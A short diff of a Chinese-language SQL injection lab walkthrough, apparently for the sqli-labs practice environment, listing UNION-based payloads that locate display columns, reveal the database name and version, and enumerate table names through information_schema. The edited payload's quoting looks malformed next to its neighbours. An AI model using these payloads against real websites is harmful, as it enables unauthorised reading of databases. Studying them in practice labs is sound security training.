@@ -11,7 +11,7 @@
 # 3、联合查询找显示位
 ## `?id=-1') union select 1,2,3 --+`(页面显示2和3)
 # 4、爆出数据库和版本
-## `?id=-1)' union select 1,database(),version() --+`(回显security和版本号)
+## `?id=-1')' union select 1,database(),version() --+`(回显security和版本号)
 # 5、爆出表名
 ## `?id=-1') union select 1,group_concat(table_name),3 from information_schema.tables where table_schema=database() --+`(回显emails,referers,uagents,users)
 # 6、爆出字段名
